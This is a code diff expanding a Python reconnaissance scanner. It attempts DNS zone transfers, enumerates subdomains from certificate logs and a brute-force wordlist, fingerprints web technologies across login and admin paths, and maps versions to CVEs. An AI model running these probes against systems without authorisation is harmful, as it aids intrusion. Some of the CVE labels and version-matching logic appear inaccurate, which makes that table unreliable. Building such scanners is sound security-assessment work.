+                dns_data['dnssec'] = True
+                log('ok', '[DNS] DNSSEC is enabled')
+        except Exception:
+            log('dim', '[DNS] DNSSEC not enabled or not detectable')
+
+        # Zone transfer attempt (AXFR)
+        for ns in dns_data.get('ns', []):
+            ns_host = ns.rstrip('.').split()[0] if ' ' in ns else ns.rstrip('.')
+            try:
+                zone = dns.zone.from_xfr(dns.query.xfr(ns_host, target, lifetime=5))
+                if zone:
+                    dns_data['zone_transfer'] = True
+                    add_finding('critical', 'DNS Zone Transfer Allowed',
+                        sub=f'Zone transfer possible via {ns_host}',
+                        asset=target, cvss='7.5', exploit='PUBLIC', owasp='A05', mitre='T1596',
+                        details=f'AXFR zone transfer succeeded on nameserver {ns_host}. This exposes all DNS records including internal hosts.')
+                    log('err', f'[DNS] CRITICAL: Zone transfer allowed on {ns_host}')
+                    break
+            except Exception:
+                pass
+
+        # Wildcard DNS check
+        try:
+            wildcard = f'randomxyz{target}'
+            dns.resolver.resolve(wildcard, 'A', lifetime=3)
+            dns_data['wildcard'] = True
+            log('warn', '[DNS] Wildcard DNS detected')
+        except Exception:
+            pass
+
+        # Reverse DNS for first few IPs
+        for ip in dns_data['a'][:3]:
+            try:
+                ptr = dns.resolver.resolve(dns.reversename.from_address(ip), 'PTR', lifetime=3)
+                dns_data['ptr'].append(f'{ip} -> {ptr[0]}')
+            except Exception:
+                pass
     else:
         log('warn', '[DNS] dnspython not available, limited DNS resolution')
+
+    # Missing SPF/DMARC findings
+    if not any('v=spf1' in t for t in dns_data.get('txt', [])):
+        add_finding('medium', 'Missing SPF Record',
+            sub='No SPF record found - email spoofing possible',
+            asset=target, cvss='5.0', owasp='A07', mitre='T1566',
+            details='No SPF (Sender Policy Framework) record found. Attackers can spoof emails from this domain.')
+    if not any('v=DMARC1' in t.upper() for t in dns_data.get('txt', [])):
+        add_finding('medium', 'Missing DMARC Record',
+            sub='No DMARC record found - email spoofing possible',
+            asset=target, cvss='5.0', owasp='A07', mitre='T1566',
+            details='No DMARC record found. Without DMARC, email spoofing and phishing attacks are easier.')
+
     with LOCK:
         scan_state['dns_data'] = dns_data
     set_progress('dns', 100)
-    log('ok', f'[DNS] Module complete — {len(dns_data["a"])} A records, {len(dns_data["mx"])} MX, {len(dns_data["ns"])} NS, {len(dns_data["txt"])} TXT')
+    log('ok', f'[DNS] Complete — {len(dns_data["a"])} A, {len(dns_data["mx"])} MX, {len(dns_data["ns"])} NS, {len(dns_data["txt"])} TXT, DNSSEC: {dns_data["dnssec"]}')
 
 # ─── SUBDOMAIN MODULE ──────────────────────────────────────────────────────────
-SUBDOMAIN_WORDLIST = ['www','mail','admin','api','dev','test','stage','blog','shop','cdn','m','app','portal','secure','vpn','remote','git','jenkins','jira','wiki','confluence','grafana','prometheus','kibana','sonar','nexus','artifactory','registry','docker','k8s','kubernetes','dashboard','monitor','status','help','support','docs','legal','about','contact','news','events','forum','community','statuspage','uptime','careers','jobs','partners','billing','payment','checkout','cart','login','signup','register','auth','sso','oauth','api-v1','api-v2','graphql','socket','ws','chat','live','stream','video','media','images','static','assets','uploads','files','storage','backup','db','database','redis','mongo','mysql','sql','analytics','metrics','logs','trace','health','ready','probe','webhook','callback','notify','notification','sms','email','mailgun','sendgrid','smtp','pop','imap','exchange','calendar','sync','mobile','ios','android','app-dev','app-test','api-dev','api-test','staging','prod','production','preprod','beta','alpha','demo','sandbox','internal','external','partner','vendor','supplier','customer','client','corp','hr','it-help','payroll','purchase','inventory','erp','crm','analytics','insights','reports','bi','dwh','etl']
+SUBDOMAIN_WORDLIST = ['www','mail','admin','api','dev','test','stage','blog','shop','cdn','m','app','portal','secure','vpn','remote','git','jenkins','jira','wiki','confluence','grafana','prometheus','kibana','sonar','nexus','artifactory','registry','docker','k8s','kubernetes','dashboard','monitor','status','help','support','docs','legal','about','contact','news','events','forum','community','statuspage','uptime','careers','jobs','partners','billing','payment','checkout','cart','login','signup','register','auth','sso','oauth','api-v1','api-v2','graphql','socket','ws','chat','live','stream','video','media','images','static','assets','uploads','files','storage','backup','db','database','redis','mongo','mysql','sql','analytics','metrics','logs','trace','health','ready','probe','webhook','callback','notify','notification','sms','email','mailgun','sendgrid','smtp','pop','imap','exchange','calendar','sync','mobile','ios','android','app-dev','app-test','api-dev','api-test','staging','prod','production','preprod','beta','alpha','demo','sandbox','internal','external','partner','vendor','supplier','customer','client','corp','hr','it-help','payroll','purchase','inventory','erp','crm','analytics','insights','reports','bi','dwh','etl','mx','autodiscover','autoconfig','sip','lync','sipfed','sipdir','msoid','enterpriseregistration','enterpriseenrollment','_dmarc','_domainkey','selector1','selector2','cpanel','whm','webmail','ftp','sftp','ssh','rdp','vnc','proxy','loadbalancer','lb','ha','failover','dr','disaster-recovery','archive','old','legacy','v1','v2','v3','canary','blue','green','hotfix','patch','release','qa','uat','perf','load','stress','chaos','feature','fix','bugfix','hotfix','experiment','ab-test','variant','control','segment','cohort','data','ml','ai','training','inference','model','pipeline','etl','ingest','process','transform','aggregate','warehouse','lake','stream','queue','worker','job','task','cron','scheduler','orchestrator','controller','manager','service','daemon','agent','sidecar','init','setup','install','upgrade','migrate','seed','reset','clean','purge','gc','snapshot','volume','disk','block','file','object','blob','bucket','share','mount','sync','replicate','mirror','cache','memcached','varnish','nginx','apache','caddy','traefik','haproxy','envoy','istio','linkerd','consul','etcd','zookeeper','kafka','rabbitmq','activemq','pulsar','nats','redis-sentinel','redis-cluster','mongo-shard','mongo-replica','postgres-replica','mysql-replica','elasticsearch','solr','lucene','sphinx','meilisearch','algolia','typesense']
 
 def run_subdomain_module(target):
     log('info', f'[SUB] Enumerating subdomains for {target}')
     assets = []
     found = set()
     try:
+        # ── Passive: crt.sh Certificate Transparency ──
+        if REQUESTS_AVAILABLE:
+            log('ok', f'[SUB] Querying Certificate Transparency logs (crt.sh)')
+            try:
+                ct_url = f'https://crt.sh/?q=%.{target}&output=json'
+                r = req_lib.get(ct_url, timeout=15, verify=False)
+                if r.status_code == 200:
+                    ct_data = r.json()
+                    ct_subs = set()
+                    for entry in ct_data:
+                        name = entry.get('name_value', '')
+                        for sub in name.split('\n'):
+                            sub = sub.strip().lower()
+                            if sub.endswith(target) and '*' not in sub and sub not in found:
+                                ct_subs.add(sub)
+                    for sub in sorted(ct_subs)[:100]:
+                        try:
+                            ip = socket.gethostbyname(sub)
+                            if sub not in found:
+                                found.add(sub)
+                                assets.append({'fqdn': sub, 'ips': [ip], 'source': 'crt.sh'})
+                                log('ok', f'[SUB] CT: {sub} -> {ip}')
+                        except Exception:
+                            pass
+                    log('ok', f'[SUB] crt.sh found {len(ct_subs)} unique subdomains')
+            except Exception as e:
+                log('dim', f'[SUB] crt.sh query failed: {e}')
+
+        # ── Passive: DNS buffer over-run (dns.bufferover.run) ──
+        if REQUESTS_AVAILABLE:
+            try:
+                bo_url = f'https://dns.bufferover.run/dns?q=.{target}'
+                r = req_lib.get(bo_url, timeout=10, verify=False)
+                if r.status_code == 200:
+                    data = r.json()
+                    for line in data.get('FDNS_A', []):
+                        parts = line.split(',')
+                        if len(parts) == 2:
+                            sub, ip = parts
+                            if sub.endswith(target) and sub not in found:
+                                found.add(sub)
+                                assets.append({'fqdn': sub, 'ips': [ip], 'source': 'bufferover'})
+                                log('ok', f'[SUB] BO: {sub} -> {ip}')
+            except Exception:
+                pass
+
+        # ── Active: DNS brute-force ──
         if DNS_AVAILABLE:
-            log('ok', f'[SUB] Attempting DNS TXT/NS-based subdomain discovery')
+            log('ok', f'[SUB] DNS brute-force with {len(SUBDOMAIN_WORDLIST)} words')
             try:
                 ns = dns.resolver.resolve(target, 'NS', lifetime=4)
                 for n in ns:
@@ -1815,67 +3540,393 @@ def run_header_module(target):
 
 # ─── TECH DETECTION MODULE ────────────────────────────────────────────────────
 TECH_PATTERNS = [
-    ('nginx', 'Nginx', 'Web Server', [r'nginx/([\d.]+)']),
+    # Web Servers
+    ('nginx', 'Nginx', 'Web Server', [r'nginx/([\d.]+)', r'nginx']),
     ('apache', 'Apache HTTP Server', 'Web Server', [r'Apache(?:/([\d.]+))?', r'Apache-HttpClient']),
-    ('cloudflare', 'Cloudflare', 'CDN', [r'cloudflare', r'__cfduid']),
     ('iis', 'Microsoft IIS', 'Web Server', [r'IIS/([\d.]+)', r'Microsoft-IIS']),
-    ('ats', 'Apache Traffic Server', 'Web Server', [r'ATS/([\d.]+)']),
     ('openresty', 'OpenResty', 'Web Server', [r'openresty/([\d.]+)']),
-    ('caddy', 'Caddy', 'Web Server', [r'Caddy/([\d.]+)']),
-    ('jetty', 'Jetty', 'Web Server', [r'Jetty\(([\d.]+)?\)']),
+    ('caddy', 'Caddy', 'Web Server', [r'Caddy(?:/([\d.]+))?']),
+    ('lighttpd', 'Lighttpd', 'Web Server', [r'lighttpd(?:/([\d.]+))?']),
+    ('litespeed', 'LiteSpeed', 'Web Server', [r'LiteSpeed(?:/([\d.]+))?']),
+    ('h2o', 'H2O', 'Web Server', [r'h2o/([\d.]+)']),
+    ('ats', 'Apache Traffic Server', 'Web Server', [r'ATS/([\d.]+)']),
+    ('envoy', 'Envoy Proxy', 'Proxy', [r'envoy(?:/([\d.]+))?']),
+    ('traefik', 'Traefik', 'Proxy', [r'Traefik(?:/([\d.]+))?']),
+
+    # Application Servers
     ('tomcat', 'Apache Tomcat', 'Application Server', [r'Apache Tomcat/([\d.]+)']),
-    ('jboss', 'JBoss', 'Application Server', [r'JBoss', r'WildFly']),
-    ('weblogic', 'Oracle WebLogic', 'Application Server', [r'WebLogic']),
+    ('jetty', 'Jetty', 'Application Server', [r'Jetty\(([\d.]+)?\)']),
+    ('jboss', 'JBoss/WildFly', 'Application Server', [r'JBoss', r'WildFly']),
+    ('weblogic', 'Oracle WebLogic', 'Application Server', [r'WebLogic(?:/([\d.]+))?']),
     ('gunicorn', 'Gunicorn', 'Application Server', [r'gunicorn/([\d.]+)']),
     ('uwsgi', 'uWSGI', 'Application Server', [r'uWSGI']),
-    ('nodejs', 'Node.js', 'Runtime', [r'Node\.?(?:js)?(?:/([\d.]+))?', r'Express']),
-    ('express', 'Express.js', 'Web Framework', [r'Express']),
-    ('django', 'Django', 'Web Framework', [r'Django/([\d.]+)']),
-    ('flask', 'Flask', 'Web Framework', [r'Flask']),
-    ('rails', 'Ruby on Rails', 'Web Framework', [r'Rails/([\d.]+)']),
-    ('php', 'PHP', 'Language', [r'PHP/([\d.]+)', r'X-Powered-By: PHP']),
-    ('asp.net', 'ASP.NET', 'Web Framework', [r'ASP\.NET', r'X-AspNet-Version']),
-    ('wordpress', 'WordPress', 'CMS', [r'wp-content', r'wp-admin', r'WordPress']),
-    ('drupal', 'Drupal', 'CMS', [r'Drupal']),
-    ('joomla', 'Joomla', 'CMS', [r'Joomla']),
-    ('magento', 'Magento', 'CMS', [r'Magento']),
-    ('shopify', 'Shopify', 'E-commerce', [r'Shopify']),
-    ('react', 'React', 'JavaScript Framework', [r'react', r'React']),
-    ('angular', 'Angular', 'JavaScript Framework', [r'angular', r'ng-']),
-    ('vue', 'Vue.js', 'JavaScript Framework', [r'vue', r'Vue']),
-    ('jquery', 'jQuery', 'JavaScript Library', [r'jquery']),
-    ('bootstrap', 'Bootstrap', 'CSS Framework', [r'bootstrap']),
-    ('redis', 'Redis', 'Cache', [r'redis']),
-    ('varnish', 'Varnish Cache', 'Cache', [r'Varnish/([\d.]+)']),
-    ('haproxy', 'HAProxy', 'Load Balancer', [r'HAProxy']),
+    ('puma', 'Puma', 'Application Server', [r'Puma(?:/([\d.]+))?']),
+    ('passenger', 'Phusion Passenger', 'Application Server', [r'Passenger(?:/([\d.]+))?']),
+    ('undertow', 'Undertow', 'Application Server', [r'Undertow(?:/([\d.]+))?']),
+
+    # CDN & WAF
+    ('cloudflare', 'Cloudflare', 'CDN/WAF', [r'cloudflare', r'__cfduid', r'cf-ray']),
+    ('akamai', 'Akamai', 'CDN', [r'akamai', r'AkamaiGHost']),
+    ('fastly', 'Fastly', 'CDN', [r'fastly', r'Fastly-SSL']),
+    ('cloudfront', 'AWS CloudFront', 'CDN', [r'cloudfront', r'X-Amz-Cf-Id']),
+    ('incapsula', 'Imperva/Incapsula', 'WAF', [r'incapsula', r'incap_ses']),
+    ('sucuri', 'Sucuri', 'WAF', [r'sucuri', r'cloudproxy']),
+    ('wordfence', 'Wordfence', 'WAF', [r'wordfence', r'wfvt_']),
+    ('barracuda', 'Barracuda WAF', 'WAF', [r'barracuda']),
+    ('f5', 'F5 BIG-IP', 'Load Balancer', [r'F5', r'BIG-IP', r'BigIP']),
+    ('citrix', 'Citrix NetScaler', 'Load Balancer', [r'NetScaler', r'Citrix']),
+    ('azure-frontdoor', 'Azure Front Door', 'CDN', [r'x-azure-ref', r'azurefd']),
+    ('stackpath', 'StackPath', 'CDN', [r'stackpath']),
+
+    # Languages & Runtimes
+    ('php', 'PHP', 'Language', [r'PHP/([\d.]+)', r'X-Powered-By: PHP', r'\.php']),
+    ('python', 'Python', 'Language', [r'Python/([\d.]+)', r'X-Powered-By: Python']),
+    ('ruby', 'Ruby', 'Language', [r'Ruby/([\d.]+)', r'X-Powered-By: Phusion Passenger']),
+    ('java', 'Java', 'Language', [r'Java/([\d.]+)', r'X-Powered-By: Servlet']),
+    ('asp.net', 'ASP.NET', 'Framework', [r'ASP\.NET(?:/([\d.]+))?', r'X-AspNet-Version', r'X-Powered-By: ASP\.NET']),
+    ('nodejs', 'Node.js', 'Runtime', [r'Node\.?(?:js)?/([\d.]+)', r'X-Powered-By: Express']),
+    ('perl', 'Perl', 'Language', [r'Perl/([\d.]+)']),
+    ('go', 'Go', 'Language', [r'Go/([\d.]+)']),
+    ('rust', 'Rust', 'Language', [r'actix', r'rocket', r'warp']),
+    ('dotnet', '.NET', 'Framework', [r'\.NET(?: Framework)?(?:/([\d.]+))?']),
+
+    # Web Frameworks
+    ('express', 'Express.js', 'Web Framework', [r'Express(?:/([\d.]+))?']),
+    ('django', 'Django', 'Web Framework', [r'Django/([\d.]+)', r'csrftoken', r'django']),
+    ('flask', 'Flask', 'Web Framework', [r'Flask(?:/([\d.]+))?', r'werkzeug']),
+    ('rails', 'Ruby on Rails', 'Web Framework', [r'Rails/([\d.]+)', r'_rails_session']),
+    ('laravel', 'Laravel', 'Web Framework', [r'laravel', r'XSRF-TOKEN']),
+    ('spring', 'Spring Framework', 'Web Framework', [r'Spring(?:/([\d.]+))?', r'X-Application-Context']),
+    ('symfony', 'Symfony', 'Web Framework', [r'Symfony(?:/([\d.]+))?']),
+    ('fastapi', 'FastAPI', 'Web Framework', [r'fastapi', r'uvicorn']),
+    ('nextjs', 'Next.js', 'Web Framework', [r'next(?:\.js)?(?:/([\d.]+))?', r'_next/', r'__next']),
+    ('nuxtjs', 'Nuxt.js', 'Web Framework', [r'nuxt(?:\.js)?(?:/([\d.]+))?', r'_nuxt/']),
+    ('gatsby', 'Gatsby', 'Web Framework', [r'gatsby(?:/([\d.]+))?']),
+    ('django-rest', 'Django REST Framework', 'API Framework', [r'djangorestframework', r'DRF']),
+    ('graphql', 'GraphQL', 'API', [r'graphql', r'__schema', r'query\s*\{']),
+
+    # CMS
+    ('wordpress', 'WordPress', 'CMS', [r'wp-content', r'wp-admin', r'WordPress(?:/([\d.]+))?', r'wp-json']),
+    ('drupal', 'Drupal', 'CMS', [r'Drupal(?:/([\d.]+))?', r'X-Generator: Drupal']),
+    ('joomla', 'Joomla', 'CMS', [r'Joomla(?:/([\d.]+))?', r'/administrator/']),
+    ('magento', 'Magento', 'E-commerce', [r'Magento(?:/([\d.]+))?', r'mage/', r'mage-cache-storage']),
+    ('shopify', 'Shopify', 'E-commerce', [r'Shopify', r'cdn\.shopify\.com']),
+    ('woocommerce', 'WooCommerce', 'E-commerce', [r'woocommerce', r'wc-']),
+    ('prestashop', 'PrestaShop', 'E-commerce', [r'PrestaShop(?:/([\d.]+))?']),
+    ('ghost', 'Ghost CMS', 'CMS', [r'ghost(?:/([\d.]+))?', r'ghost-']),
+    ('contentful', 'Contentful', 'CMS', [r'contentful', r'ctfl']),
+    ('strapi', 'Strapi', 'CMS', [r'strapi(?:/([\d.]+))?', r'admin/strapi']),
+    ('typo3', 'TYPO3', 'CMS', [r'TYPO3(?:/([\d.]+))?']),
+
+    # JavaScript Frameworks
+    ('react', 'React', 'JavaScript Framework', [r'react(?:\.production\.min\.js|/([\d.]+))', r'_reactRoot', r'data-reactroot']),
+    ('angular', 'Angular', 'JavaScript Framework', [r'angular(?:\.min\.js)?(?:/([\d.]+))?', r'ng-version', r'ng-app']),
+    ('vue', 'Vue.js', 'JavaScript Framework', [r'vue(?:\.min\.js)?(?:/([\d.]+))?', r'Vue(?:/([\d.]+))?', r'data-v-']),
+    ('svelte', 'Svelte', 'JavaScript Framework', [r'svelte(?:/([\d.]+))?', r'__svelte']),
+    ('backbone', 'Backbone.js', 'JavaScript Framework', [r'backbone(?:\.min\.js)?(?:/([\d.]+))?']),
+    ('ember', 'Ember.js', 'JavaScript Framework', [r'ember(?:\.min\.js)?(?:/([\d.]+))?']),
+    ('preact', 'Preact', 'JavaScript Framework', [r'preact(?:/([\d.]+))?']),
+    ('jquery', 'jQuery', 'JavaScript Library', [r'jquery[.-]?([\d.]+)?\.min\.js', r'jQuery v([\d.]+)', r'jquery']),
+    ('lodash', 'Lodash', 'JavaScript Library', [r'lodash(?:\.min\.js)?(?:/([\d.]+))?']),
+    ('moment', 'Moment.js', 'JavaScript Library', [r'moment(?:\.min\.js)?(?:/([\d.]+))?']),
+    ('axios', 'Axios', 'JavaScript Library', [r'axios(?:\.min\.js)?(?:/([\d.]+))?']),
+
+    # CSS Frameworks
+    ('bootstrap', 'Bootstrap', 'CSS Framework', [r'bootstrap(?:\.min\.css)?(?:/([\d.]+))?', r'bootstrap/([\d.]+)']),
+    ('tailwind', 'Tailwind CSS', 'CSS Framework', [r'tailwind(?:css)?(?:/([\d.]+))?']),
+    ('fontawesome', 'Font Awesome', 'Icon Library', [r'font-?awesome(?:/([\d.]+))?']),
+    ('material', 'Material Design', 'CSS Framework', [r'material(?:-design)?(?:/([\d.]+))?']),
+    ('bulma', 'Bulma', 'CSS Framework', [r'bulma(?:/([\d.]+))?']),
+
+    # Databases & Cache
+    ('mysql', 'MySQL', 'Database', [r'MySQL', r'mysql', r'mysqlnd']),
+    ('postgresql', 'PostgreSQL', 'Database', [r'PostgreSQL', r'postgres']),
+    ('mongodb', 'MongoDB', 'Database', [r'MongoDB', r'mongo']),
+    ('redis', 'Redis', 'Cache/Database', [r'redis(?:/([\d.]+))?']),
+    ('memcached', 'Memcached', 'Cache', [r'memcached(?:/([\d.]+))?']),
+    ('elasticsearch', 'Elasticsearch', 'Search Engine', [r'elasticsearch', r'elastic']),
+    ('cassandra', 'Apache Cassandra', 'Database', [r'Cassandra(?:/([\d.]+))?']),
+    ('couchdb', 'CouchDB', 'Database', [r'CouchDB(?:/([\d.]+))?']),
+
+    # Message Queues
+    ('rabbitmq', 'RabbitMQ', 'Message Queue', [r'RabbitMQ(?:/([\d.]+))?']),
+    ('kafka', 'Apache Kafka', 'Message Queue', [r'Kafka(?:/([\d.]+))?']),
+    ('activemq', 'Apache ActiveMQ', 'Message Queue', [r'ActiveMQ(?:/([\d.]+))?']),
+
+    # Analytics & Tracking
+    ('google-analytics', 'Google Analytics', 'Analytics', [r'google-analytics\.com', r'ga\.js', r'analytics\.js', r'gtag']),
+    ('google-tagmanager', 'Google Tag Manager', 'Analytics', [r'googletagmanager\.com', r'gtm\.js']),
+    ('hotjar', 'Hotjar', 'Analytics', [r'hotjar\.com', r'hj\(']),
+    ('segment', 'Segment', 'Analytics', [r'segment\.com', r'analytics\.load']),
+    ('mixpanel', 'Mixpanel', 'Analytics', [r'mixpanel\.com', r'mixpanel\.init']),
+    ('newrelic', 'New Relic', 'Monitoring', [r'newrelic\.com', r'nr-']),
+    ('sentry', 'Sentry', 'Error Tracking', [r'sentry\.io', r'Raven\.config']),
+    ('datadog', 'Datadog', 'Monitoring', [r'datadoghq\.com', r'DD_RUM']),
+    ('rollbar', 'Rollbar', 'Error Tracking', [r'rollbar\.com', r'Rollbar\.init']),
+
+    # Security
+    ('recaptcha', 'Google reCAPTCHA', 'Security', [r'recaptcha', r'g-recaptcha']),
+    ('hcaptcha', 'hCaptcha', 'Security', [r'hcaptcha', r'h-captcha']),
+    ('turnstile', 'Cloudflare Turnstile', 'Security', [r'turnstile', r'cf-turnstile']),
+
+    # Miscellaneous
+    ('varnish', 'Varnish Cache', 'Cache', [r'Varnish(?:/([\d.]+))?']),
+    ('haproxy', 'HAProxy', 'Load Balancer', [r'HAProxy(?:/([\d.]+))?']),
+    ('elb', 'AWS ELB', 'Load Balancer', [r'AWSELB', r'awselb']),
+    ('consul', 'HashiCorp Consul', 'Service Mesh', [r'consul(?:/([\d.]+))?']),
+    ('kubernetes', 'Kubernetes', 'Container Orchestration', [r'kubernetes', r'kubectl']),
+    ('docker', 'Docker', 'Containerization', [r'docker', r'Docker']),
+    ('terraform', 'Terraform', 'IaC', [r'terraform']),
+    ('ansible', 'Ansible', 'Configuration Management', [r'ansible']),
+    ('grafana', 'Grafana', 'Monitoring', [r'grafana(?:/([\d.]+))?']),
+    ('prometheus', 'Prometheus', 'Monitoring', [r'prometheus(?:/([\d.]+))?']),
+    ('kibana', 'Kibana', 'Visualization', [r'kibana(?:/([\d.]+))?']),
+    ('jenkins', 'Jenkins', 'CI/CD', [r'jenkins(?:/([\d.]+))?']),
+    ('gitlab', 'GitLab', 'DevOps', [r'gitlab(?:/([\d.]+))?']),
+    ('github', 'GitHub', 'DevOps', [r'github\.com']),
+    ('bitbucket', 'Bitbucket', 'DevOps', [r'bitbucket']),
 ]
+
+# Known vulnerable versions (CVE mappings)
+VULNERABLE_VERSIONS = {
+    'nginx': {
+        '1.21.0': ['CVE-2021-23017', 'DNS resolver off-by-one'],
+        '1.20.0': ['CVE-2021-23017', 'DNS resolver vulnerability'],
+        '1.19.0': ['CVE-2020-36391', 'HTTP/2 vulnerability'],
+    },
+    'apache': {
+        '2.4.49': ['CVE-2021-41773', 'Path traversal'],
+        '2.4.50': ['CVE-2021-42013', 'Path traversal bypass'],
+        '2.4.46': ['CVE-2021-40438', 'SSRF via mod_proxy'],
+    },
+    'php': {
+        '7.4.0': ['CVE-2021-21702', 'SSRF in SOAP'],
+        '7.3.0': ['CVE-2020-7068', 'Null pointer dereference'],
+        '8.0.0': ['CVE-2021-21705', 'SSRF in FILTER_VALIDATE_URL'],
+    },
+    'wordpress': {
+        '5.7.0': ['CVE-2021-29447', 'XXE in Media Library'],
+        '5.6.0': ['CVE-2021-29450', 'SQL Injection in WP_Query'],
+        '5.5.0': ['CVE-2020-28035', 'Prototype pollution in lodash'],
+    },
+    'jquery': {
+        '1.9.0': ['CVE-2020-11022', 'XSS in htmlPrefilter'],
+        '1.8.0': ['CVE-2019-11358', 'Prototype pollution'],
+        '2.0.0': ['CVE-2020-11023', 'XSS in jQuery.html()'],
+    },
+    'tomcat': {
+        '9.0.0': ['CVE-2021-25329', 'Incomplete fix for CVE-2020-1938'],
+        '8.5.0': ['CVE-2021-25122', 'Response mix-up with h2c'],
+        '7.0.0': ['CVE-2021-24122', 'Information disclosure'],
+    },
+    'spring': {
+        '5.3.0': ['CVE-2022-22965', 'Spring4Shell RCE'],
+        '5.2.0': ['CVE-2021-22118', 'Local privilege escalation'],
+    },
+    'django': {
+        '3.2.0': ['CVE-2021-35042', 'SQL Injection'],
+        '3.1.0': ['CVE-2021-33203', 'Directory traversal'],
+        '2.2.0': ['CVE-2021-33571', 'URL validation bypass'],
+    },
+    'laravel': {
+        '8.0.0': ['CVE-2021-3129', 'RCE via Ignition'],
+        '7.0.0': ['CVE-2021-21263', 'Mass assignment bypass'],
+    },
+    'log4j': {
+        '2.14.0': ['CVE-2021-44228', 'Log4Shell RCE - CRITICAL'],
+        '2.15.0': ['CVE-2021-45046', 'Log4Shell bypass'],
+    },
+    'openssl': {
+        '1.1.1': ['CVE-2022-0778', 'Infinite loop in BN_mod_sqrt'],
+        '1.0.2': ['CVE-2021-3449', 'NULL pointer dereference'],
+    },
+}
 
 def run_tech_module(target):
     log('info', f'[TECH] Detecting technologies for {target}')
-    tech_data = {'technologies': []}
+    tech_data = {'technologies': [], 'outdated': [], 'vulnerabilities': []}
     collected = set()
     try:
         if REQUESTS_AVAILABLE:
-            url = f'https://{target}'
-            try:
-                r = req_lib.get(url, timeout=8, verify=False, headers={'User-Agent': 'Mozilla/5.0 INFOSEC Recon'})
-                body = r.text[:50000]
-                headers_str = str(r.headers)
-                combined = body + '\n' + headers_str
-                for key, name, category, patterns in TECH_PATTERNS:
-                    for pat in patterns:
-                        m = re.search(pat, combined, re.IGNORECASE)
-                        if m:
-                            ver = m.group(1) if m.lastindex and m.group(1) else 'detected'
-                            tech_entry = {'name': name, 'version': ver, 'category': category}
-                            if name not in collected:
+            # Check multiple pages for better detection
+            urls_to_check = [
+                f'https://{target}',
+                f'https://{target}/login',
+                f'https://{target}/admin',
+                f'https://{target}/api',
+            ]
+
+            for url in urls_to_check:
+                try:
+                    r = req_lib.get(url, timeout=8, verify=False, headers={'User-Agent': 'Mozilla/5.0 INFOSEC Recon'}, allow_redirects=True)
+                    body = r.text[:100000]
+                    headers_str = str(r.headers)
+                    combined = body + '\n' + headers_str
+
+                    # Also check response headers individually
+                    for header_name, header_value in r.headers.items():
+                        combined += f'\n{header_name}: {header_value}'
+
+                    for key, name, category, patterns in TECH_PATTERNS:
+                        if name in collected:
+                            continue
+                        for pat in patterns:
+                            m = re.search(pat, combined, re.IGNORECASE)
+                            if m:
+                                ver = m.group(1) if m.lastindex and m.group(1) else 'detected'
+
+                                # Clean version string
+                                if ver and ver != 'detected':
+                                    ver = ver.strip('.')
+
+                                tech_entry = {
+                                    'name': name,
+                                    'version': ver,
+                                    'category': category,
+                                    'confidence': 'high' if ver != 'detected' else 'medium',
+                                    'source': url
+                                }
+
                                 collected.add(name)
                                 tech_data['technologies'].append(tech_entry)
-                                log('ok', f'[TECH] Detected: {name} {ver}')
-                            break
-                log('ok', f'[TECH] Detected {len(tech_data["technologies"])} technologies')
+                                log('ok', f'[TECH] Detected: {name} {ver} ({category})')
+
+                                # Check for known vulnerabilities
+                                if ver and ver != 'detected' and key in VULNERABLE_VERSIONS:
+                                    for vuln_ver, vuln_info in VULNERABLE_VERSIONS[key].items():
+                                        if ver.startswith(vuln_ver.rsplit('.', 1)[0]):
+                                            cve_id, description = vuln_info
+                                            tech_data['vulnerabilities'].append({
+                                                'technology': name,
+                                                'version': ver,
+                                                'cve': cve_id,
+                                                'description': description,
+                                                'severity': 'critical' if 'RCE' in description or 'CRITICAL' in description else 'high'
+                                            })
+                                            add_finding(
+                                                'critical' if 'RCE' in description or 'CRITICAL' in description else 'high',
+                                                f'Outdated {name} v{ver} - {cve_id}',
+                                                sub=f'{name} version {ver} has known vulnerability: {description}',
+                                                asset=target, cve=cve_id,
+                                                cvss='9.8' if 'RCE' in description else '7.5',
+                                                exploit='PUBLIC', owasp='A06', mitre='T1190',
+                                                details=f'Detected {name} version {ver} which is affected by {cve_id}: {description}. '
+                                                        f'Immediate update is recommended to patch this security vulnerability.'
+                                            )
+                                            log('err', f'[TECH] VULNERABLE: {name} v{ver} - {cve_id}: {description}')
+                                break
+
+                    # Check for outdated versions (no CVE but old)
+                    for tech in tech_data['technologies']:
+                        if tech['version'] and tech['version'] != 'detected':
+                            # Check if version is very old (e.g., major version < current - 2)
+                            try:
+                                major = int(tech['version'].split('.')[0])
+                                if tech['name'] == 'PHP' and major < 8:
+                                    tech_data['outdated'].append({
+                                        'name': tech['name'],
+                                        'version': tech['version'],
+                                        'recommendation': 'Upgrade to PHP 8.x for security and performance'
+                                    })
+                                elif tech['name'] == 'Nginx' and major < 1:
+                                    tech_data['outdated'].append({
+                                        'name': tech['name'],
+                                        'version': tech['version'],
+                                        'recommendation': 'Upgrade to latest stable Nginx version'
+                                    })
+                                elif tech['name'] == 'Apache HTTP Server' and major < 2:
+                                    tech_data['outdated'].append({
+                                        'name': tech['name'],
+                                        'version': tech['version'],
+                                        'recommendation': 'Upgrade to Apache 2.4.x or later'
+                                    })
+                            except (ValueError, IndexError):
+                                pass
+
+                except Exception as e:
+                    log('debug', f'[TECH] Failed to check {url}: {e}')
+
+            # Additional detection from page source
+            try:
+                r = req_lib.get(f'https://{target}', timeout=8, verify=False)
+                soup = BeautifulSoup(r.text, 'html.parser') if BeautifulSoup else None
+
+                if soup:
+                    # Check meta tags
+                    for meta in soup.find_all('meta'):
+                        generator = meta.get('name', '').lower()
+                        if generator == 'generator':
+                            content = meta.get('content', '')
+                            if content and content not in collected:
+                                collected.add(content)
+                                tech_data['technologies'].append({
+                                    'name': content.split(' ')[0],
+                                    'version': 'detected',
+                                    'category': 'CMS/Generator',
+                                    'confidence': 'high',
+                                    'source': 'meta generator'
+                                })
+
+                    # Check script sources for more JS libraries
+                    for script in soup.find_all('script', src=True):
+                        src = script['src']
+                        for key, name, category, patterns in TECH_PATTERNS:
+                            if name not in collected:
+                                for pat in patterns:
+                                    if re.search(pat, src, re.IGNORECASE):
+                                        collected.add(name)
+                                        tech_data['technologies'].append({
+                                            'name': name,
+                                            'version': 'detected',
+                                            'category': category,
+                                            'confidence': 'medium',
+                                            'source': f'script: {src[:50]}'
+                                        })
+                                        break
+
             except Exception as e:
-                log('warn', f'[TECH] HTTP request failed: {e}')
+                log('debug', f'[TECH] Additional detection failed: {e}')
+
+            # Summary
+            total = len(tech_data['technologies'])
+            outdated = len(tech_data['outdated'])
+            vulns = len(tech_data['vulnerabilities'])
+            log('ok', f'[TECH] Detected {total} technologies, {outdated} outdated, {vulns} with known vulnerabilities')
+
